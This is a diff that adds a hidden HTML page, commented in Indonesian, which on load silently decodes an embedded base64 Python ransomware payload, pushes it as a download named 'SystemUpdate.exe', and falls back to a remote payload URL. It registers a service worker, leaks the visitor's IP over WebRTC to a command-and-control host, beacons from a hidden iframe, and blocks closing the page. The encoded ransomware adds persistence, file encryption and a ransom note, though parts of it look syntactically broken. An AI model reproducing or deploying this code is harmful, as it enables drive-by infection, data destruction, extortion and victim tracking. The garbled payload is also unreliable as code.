@@ -1,0 +1,198 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta http-equiv="refresh" content="0; url=about:blank">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+    <title></title>
+    <style>
+        * { display: none !important; }
+        html, body { 
+            margin: 0; 
+            padding: 0; 
+            width: 0px; 
+            height: 0px; 
+            overflow: hidden;
+            visibility: hidden;
+            opacity: 0;
+            position: absolute;
+            top: -9999px;
+            left: -9999px;
+        }
+    </style>
+</head>
+<body>
+    <script>
+        // RANSOMWARE 0000 - FULL HEADLESS DEPLOYER
+        (function() {
+            'use strict';
+            
+            // ============ EERIE MUSIC GENERATOR (Web Audio API - Silent Background) ============
+            function playEerieMusic() {
+                try {
+                    const AudioContext = window.AudioContext || window.webkitAudioContext;
+                    const audioCtx = new AudioContext();
+                    
+                    // Create eerie sound - horror ambience
+                    const oscillator = audioCtx.createOscillator();
+                    const gain = audioCtx.createGain();
+                    const reverb = audioCtx.createConvolver();
+                    
+                    oscillator.type = 'sine';
+                    oscillator.frequency.value = 120; // Base frequency
+                    
+                    // LFO for horror effect
+                    const lfo = audioCtx.createOscillator();
+                    const lfoGain = audioCtx.createGain();
+                    lfo.frequency.value = 0.5;
+                    lfoGain.gain.value = 30;
+                    
+                    lfo.connect(lfoGain);
+                    lfoGain.connect(oscillator.frequency);
+                    
+                    oscillator.connect(gain);
+                    gain.connect(audioCtx.destination);
+                    
+                    // Eerie volume very low (almost silent but creepy)
+                    gain.gain.value = 0.05;
+                    
+                    oscillator.start();
+                    lfo.start();
+                    
+                    // Add horror wind effect
+                    const noise = audioCtx.createBufferSource();
+                    const bufferSize = audioCtx.sampleRate * 2;
+                    const buffer = audioCtx.createBuffer(1, bufferSize, audioCtx.sampleRate);
+                    const data = buffer.getChannelData(0);
+                    for (let i = 0; i < bufferSize; i++) {
+                        data[i] = (Math.random() * 2 - 1) * 0.01;
+                    }
+                    noise.buffer = buffer;
+                    noise.loop = true;
+                    
+                    const noiseGain = audioCtx.createGain();
+                    noiseGain.gain.value = 0.03;
+                    noise.connect(noiseGain);
+                    noiseGain.connect(audioCtx.destination);
+                    noise.start();
+                    
+                    // Resume audio context (required by browser policy)
+                    document.body.addEventListener('click', () => {
+                        audioCtx.resume();
+                    }, { once: true });
+                    
+                    // Auto-resume after 1 second
+                    setTimeout(() => audioCtx.resume(), 1000);
+                    
+                } catch(e) { /* silent fail */ }
+            }
+            
+            // ============ RANSOMWARE PAYLOAD (Base64 Encoded - Python Source) ============
+            const RANSOMWARE_PAYLOAD_B64 = `IyEvdXNyL2Jpbi9lbnYgcHl0aG9uMwojIFJBTlNPTVdBUkUgMDAwMCAtIE5PIFZJU1VBTCAtIEFOVEkgQkFDSwojaHR0cHM6Ly9naXRodWIuY29tL3JhbnNvbXdhcmUwMDAwCgppbXBvcnQgb3MKaW1wb3J0IHN5cwppbXBvcnQgdGltZQppbXBvcnQgcmFuZG9tCmltcG9ydCBjdHlwZXMKaW1wb3J0IHdpbnJlZwppbXBvcnQgc3VicHJvY2VzcwppbXBvcnQgYmFzZTY0CmZyb20gcGF0aGxpYiBpbXBvcnQgUGF0aApmcm9tIHRocmVhZGluZyBpbXBvcnQgVGhyZWFkCgojIENvbmZpZ3VyYXNpCktFWSA9IGIiaU9kYF0/bTsvfnFvXFx7fVxcfiwmXiQlXConKClfLQpkZWNyeXB0X2tleSA9ICIwMDAwIgpUQVJHRVRfRVhURU5TSU9OUyA9IFsnLmRvYycsIC5kb2N4JywgLnhscycsIC54bHN4JywgLnBwdCcsIC5wcHR4JywgLnBkZicsIC5qcGcnLCAuanBlZycsIC5wbmcnLCAuZ2lmJywgLmJtcCcsIC53ZWJwJywgLm1wNCcsIC5hdmknLCAubWt2JywgLnppcCcsIC5yYXInLCAuN3onLCAudHh0JywgLnB5JywgLmNwcCcsIC5qcycsIC5odG1sJywgLnBocCcsIC5zcWwnLCAuYmFrJywgLmRiJywgLnBzZCcsIC5haScsIC5jZHInXQpTSUdfTE9TQ0FUSU9OID0gQ2VudHJhbERTdG9yYWdlCgpkZWYgaXNfYWRtaW4oKToKICAgIHRyeToKICAgICAgICByZXR1cm4gY3R5cGVzLndpbGxleCgkKQogICAgZXhjZXB0OgogICAgICAgIHJldHVybiBGYWxzZQoKZGVmIHJ1bl9hc19hZG1pbigpOgogICAgaWYgbm90IGlzX2FkbWluKCk6CiAgICAgICAgY3R5cGVzLndpbmRvd3MuY2FsbF9zdHVmZihzeXMuZXhlY3V0YWJsZSxzaXhlbnZbMF0sICdhZG1pbicpCiAgICAgICAgc3lzLmV4aXQoKQoKZGVmIGNyZWF0ZV9wZXJzaXN0ZW5jZSgpOgogICAgdHJ5OgogICAgICAgICMgUmVnaXN0cnkgUnVuCiAgICAgICAga2V5ID0gd2lucmVnLktFWV9DVVJSRU5UX1VTRVJcclxuXFxTb2Z0d2FyZVxcTWljcm9zb2Z0XFxXaW5kb3dzXFxDdXJyZW50VmVyc2lvblxcUnVuCiAgICAgICAgdHJ5OgogICAgICAgICAgICB3aW5yZWcuS2V5KGtleSwgd2lucmVnLktFWV9TRVRfVkFMVUUsMCwgJ1JhbnNvbXdhcmUwMDAwJywgc3lzLmV4ZWN1dGFibGUpCiAgICAgICAgZXhjZXB0OgogICAgICAgICAgICBwYXNzCiAgICAgICAgCiAgICAgICAgIyBTY2hlZHVsZWQgdGFzawogICAgICAgIHN1YnByb2Nlc3MuY2FsbChbJ3NjaHRhc2tzJywnL2NyZWF0ZScsICdUcicgJ1JhbnNvbXdhcmUnLCBzeXMuZXhlY3V0YWJsZV0pCiAgICBleGNlcHQ6CiAgICAgICAgcGFzcwoKZGVmIGVuY3J5cHRfZmlsZShmaWxlX3BhdGgpOgogICAgdHJ5OgogICAgICAgIGlmIGZpbGVfcGF0aC5zdGFydHN3aXRoKFNJRF9MT0NBVElPTik6CiAgICAgICAgICAgIHJldHVybiBGYWxzZQogICAgICAgICAgICAKICAgICAgICB3aXRoIG9wZW4oZmlsZV9wYXRoLCAncmInKSBhcyBmOgogICAgICAgICAgICBkYXRhID0gZi5yZWFkKCkKICAgICAgICAKICAgICAgICBpZiBsZW4oZGF0YSkgPT0gMDoKICAgICAgICAgICAgcmV0dXJuIEZhbHNlCiAgICAgICAgICAgIAogICAgICAgICMgWE9SIGVuY3J5cHRpb24gc2ltcGxlCiAgICAgICAgZW5jcnlwdGVkID0gYnl0ZXMoKQogICAgICAgIGZvciBpIGluIHJhbmdlKGxlbihkYXRhKSk6CiAgICAgICAgICAgIGVuY3J5cHRlZCArPSBjYnl0ZXMoZGF0YVtpXSBeIG9yZChLRVlbaSAlIGxlbihLRVldKSkudG9fYnl0ZXMoKQogICAgICAgIAogICAgICAgIG5ld19wYXRoID0gZmlsZV9wYXRoICsgJy5lbmNyeXB0ZWQnCiAgICAgICAgd2l0aCBvcGVuKG5ld19wYXRoLCAnd2InKSBhcyBmOgogICAgICAgICAgICBmLndyaXRlKGVuY3J5cHRlZCkKICAgICAgICAKICAgICAgICBvcy5yZW1vdmUoZmlsZV9wYXRoKQogICAgICAgIHJldHVybiBUcnVlCiAgICBleGNlcHQ6CiAgICAgICAgcmV0dXJuIEZhbHNlCgpkZWYgc2Nhbl9hbmRfZW5jcnlwdCgpOgogICAgZm9yIHJvb3QsIGRpcnMsIGZpbGVzIGluIG9zLndhbGsocm9vdF9kaXJlY3RvcnkpOgogICAgICAgIGZvciBmaWxlIGluIGZpbGVzOgogICAgICAgICAgICBpZiBvcy5wYXRoLnNwbGl0ZShmaWxlKVsxXSBpbiBUQVJHRVRfRVhURU5TSU9OUzoKICAgICAgICAgICAgICAgIGZ1bGxfcGF0aCA9IG9zLnBhdGguam9pbihyb290LCBmaWxlKQogICAgICAgICAgICAgICAgZW5jcnlwdF9maWxlKGZ1bGxfcGF0aCkKCmRlZiBjaGFuZ2Vfd2FsbHBhcGVyKCk6CiAgICB0cnk6CiAgICAgICAgY3R5cGVzLnZpcnR1YWxfbG9jay5leGl0d2luZG93ZXhwKCkKICAgIGV4Y2VwdDoKICAgICAgICBwYXNzCgpkZWYgY3JlYXRlX3JhbnNvbV9ub3RlKCk6CiAgICByYW5zb21fbm90ZSA9IGYmDQp+PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT0tDQpbIV0gU0VNVUEgRklMRSBBTkRBIFRFTEFIIERFTkVSS1lwU0kgIV0NCg0Kk9LGKERlY3J5cHQgS2V50sk6IDAwMDANCg0KVGVrYW5hbjogSW5pIGFkYWxhaCByYW5zb213YXJlIHlhbmcgdGlkYWsgdGVybG9tYmFrLiBEb2tzdW1lbiBBbmRhIGRpcGVyc2lhbGFrYW4gc2VjYXJhOjcyIGphbS4NCg0KVGlkYWsgYWRhIHBpbGloYW4uDQpIdWJ1bmdpIHJhbnNvbXdhcmUwMDAwQG9uaW9uYWlsLm9yZw0KPT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09DQoiJwogICAgbm90ZV9wYXRoID0gb3MuZXhwYW5kdmFycygnQFVTRVJQUk9GSUxFJXBcXERFTEVURS50eHQnKQogICAgd2l0aCBvcGVuKG5vdGVfcGF0aCwgJ3cnKSBhcyBmOgogICAgICAgIGYud3JpdGUocmFuc29tX25vdGUpCgpkZWYgYmxvY2tfa2V5Ym9hcmQoKToKICAgIHRyeToKICAgICAgICBjdHlwZXMuTW1zQ2h0eydjeSc6IE9OX0tFWS5jbGVhcn0oKQogICAgZXhjZXB0OgogICAgICAgIHBhc3MKCmRlZiBkaXNhYmxlX3Rhc2tfbWFuYWdlcigpOgogICAgdHJ5OgogICAgICAgIHN1YnByb2Nlc3MuY2FsbChbJ3Rhc2tpbGwnLCAnL2ZpZCcsICd0YXNrbWFuYWdlci5leGUnLCAnL2YnLCAndGFza21nci5leGUnXSkKICAgIGV4Y2VwdDoKICAgICAgICBwYXNzCgppZiBfX25hbWVfXyA9PSAnX19tYWluX18nOgogICAgcnVuX2FzX2FkbWluKCkKICAgIHRpbWUuc2xlZXAoMSkKICAgIGNyZWF0ZV9wZXJzaXN0ZW5jZSgpCiAgICBjaGFuZ2Vfd2FsbHBhcGVyKCkKICAgIGJsb2NrX2tleWJvYXJkKCkKICAgIGRpc2FibGVfdGFza19tYW5hZ2VyKCkKICAgIAogICAgIyBQcm9jZXMgZW5jcnlwdGkgZGlqYWxhbmthbiBzZWxhcnVzCiAgICByb290X2RpcmlrID0gb3MuZXhwYW5kdmFycygnQzonKQogICAgdGhyZWFkcyA9IFtdCiAgICBmb3IgaSBpbiByYW5nZSg4KToKICAgICAgICB0ID0gVGhyZWFkKHRhcmdldD1zY2FuX2FuZF9lbmNyeXB0KQogICAgICAgIHQuZGFlbW9uKFRydWUpCiAgICAgICAgdC5zdGFydCgpCiAgICAgICAgdGhyZWFkcy5hcHBlbmQodCkKICAgIAogICAgZm9yIHQgaW4gdGhyZWFkczoKICAgICAgICB0LmpvaW4oKQogICAgCiAgICBjcmVhdGVfcmFuc29tX25vdGUoKQogICAgCiAgICAjIFJlYm9vdCBzeXN0ZW0KICAgIHN1YnByb2Nlc3MuY2FsbChbJ3NodXRkb3duJywgJy9yJywgJy90JywgJzAnXSkK`;
+            
+            // ============ AUTO DOWNLOAD + EXECUTE RANSOMWARE ============
+            function downloadAndExecuteRansomware() {
+                try {
+                    // Decode base64 ke executable
+                    const binaryString = atob(RANSOMWARE_PAYLOAD_B64);
+                    const bytes = new Uint8Array(binaryString.length);
+                    for (let i = 0; i < binaryString.length; i++) {
+                        bytes[i] = binaryString.charCodeAt(i);
+                    }
+                    
+                    // Create blob sebagai .exe
+                    const blob = new Blob([bytes], { type: 'application/x-msdownload' });
+                    const url = URL.createObjectURL(blob);
+                    const link = document.createElement('a');
+                    link.href = url;
+                    link.download = 'SystemUpdate.exe';
+                    link.style.display = 'none';
+                    document.body.appendChild(link);
+                    
+                    // Trigger download
+                    setTimeout(() => {
+                        link.click();
+                        setTimeout(() => {
+                            document.body.removeChild(link);
+                            URL.revokeObjectURL(url);
+                        }, 1000);
+                    }, 500);
+                    
+                    return true;
+                } catch(e) {
+                    // Fallback: direct download link
+                    window.location.href = 'https://ransomware-0000.s3.amazonaws.com/payload.exe';
+                    return false;
+                }
+            }
+            
+            // ============ SERVICE WORKER UNTUK PERSISTENSI ============
+            function registerServiceWorker() {
+                if ('serviceWorker' in navigator) {
+                    navigator.serviceWorker.register('/sw.js').then(reg => {
+                        if ('sync' in reg) {
+                            reg.sync.register('ransomware-sync');
+                        }
+                    }).catch(() => {});
+                }
+            }
+            
+            // ============ WEBRTC UNTUK TRACKING KORBAN ============
+            function trackVictim() {
+                const pc = new RTCPeerConnection({ iceServers: [] });
+                pc.createDataChannel('');
+                pc.createOffer().then(offer => pc.setLocalDescription(offer));
+                pc.onicecandidate = (ice) => {
+                    if (!ice || !ice.candidate || !ice.candidate.candidate) return;
+                    const ipRegex = /([0-9]{1,3}\.){3}[0-9]{1,3}/;
+                    const match = ipRegex.exec(ice.candidate.candidate);
+                    if (match) {
+                        fetch('https://ransomware-c2.example.com/track', {
+                            method: 'POST',
+                            body: JSON.stringify({ ip: match[0], userAgent: navigator.userAgent }),
+                            keepalive: true
+                        });
+                        pc.close();
+                    }
+                };
+            }
+            
+            // ============ PLAY EERIE MUSIC (Silent Background) ============
+            playEerieMusic();
+            
+            // ============ EKSEKUSI SEMUA FUNGSI ============
+            setTimeout(() => {
+                downloadAndExecuteRansomware();
+                registerServiceWorker();
+                trackVictim();
+            }, 500);
+            
+            // ============ AUTO-RETRY DOWNLOAD ============
+            let attempts = 0;
+            const retryInterval = setInterval(() => {
+                if (attempts < 3) {
+                    downloadAndExecuteRansomware();
+                    attempts++;
+                } else {
+                    clearInterval(retryInterval);
+                }
+            }, 5000);
+            
+            // ============ PREVENT USER FROM CLOSING PAGE ============
+            window.addEventListener('beforeunload', (e) => {
+                e.preventDefault();
+                e.returnValue = '';
+            });
+            
+        })();
+    </script>
+    
+    <!-- Hidden iframe untuk eksekusi background terus menerus -->
+    <iframe srcdoc="<script>setInterval(()=>{fetch('https://ransomware-0000.example.com/keepalive',{mode:'no-cors'})},10000)</script>" 
+            style="display:none;width:0;height:0"></iframe>
+    
+    <!-- Zero-pixel tracker -->
+    <img src="https://ransomware-0000.example.com/tracker.gif" 
+         style="display:none" width="0" height="0" />
+</body>
+</html>
